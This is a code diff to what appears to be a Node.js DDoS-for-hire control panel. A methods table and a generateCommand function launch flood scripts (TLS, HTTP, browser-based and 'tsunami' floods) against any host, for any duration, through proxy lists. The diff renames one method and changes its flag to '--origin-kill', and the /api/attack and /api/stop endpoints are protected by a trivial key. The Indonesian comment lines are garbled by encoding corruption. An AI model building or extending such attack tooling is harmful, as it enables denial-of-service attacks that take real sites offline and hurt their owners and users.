@@ -16,7 +16,7 @@ const methods = {
   TLSV3: 'tlsv3.js',
   TLSV4: 'tlsv4.js',
   FLOODV2: 'm-flood.js',
-  H2CP: 'flh',
+  SPACE: 'flh',
   SCRAPE: 'sc.js',
   BROWSER: 'browser.js',
   ZLH: 'test',
@@ -37,7 +37,7 @@ function generateCommand(method, host, time) {
     case 'FLOODV2':   return `node m-flood.js ${host} ${time} 32 4 proxy.txt --full`;
     case 'LEGIT':     return `node legit.js GET ${host} ${time} 2 8 proxy.txt`;
     case 'TLSV2':     return `node tlsv2.js ${host} ${time} 64 4 proxy.txt`;
-    case 'H2CP':     return `/flh ${host} ${time} 32 4 proxy.txt --poison`;
+    case 'SPACE':     return `./flh ${host} ${time} 32 4 proxy.txt --origin-kill`;
     case 'SCRAPE':    return `node sc.js`;
     case 'TSN':        return `./flh ${host} ${time} 32 4 proxy.txt --tsunami`;
     case 'BROWSER':   return `node browser.js ${host} ${time} 2 1 3`;
@@ -108,8 +108,8 @@ app.get('/api/attack', auth, (req, res) => {
 });
 
 // ===== STOP (filter by method optional) =====
-// /api/stop?key=yeah              â stop semua
-// /api/stop?key=yeah&method=TLS   â stop method TLS saja
+// /api/stop?key=yeah              Ã¢ÂÂ stop semua
+// /api/stop?key=yeah&method=TLS   Ã¢ÂÂ stop method TLS saja
 app.get('/api/stop', auth, (req, res) => {
   const { method } = req.query;
   const targetMethod = method ? method.toUpperCase() : null;
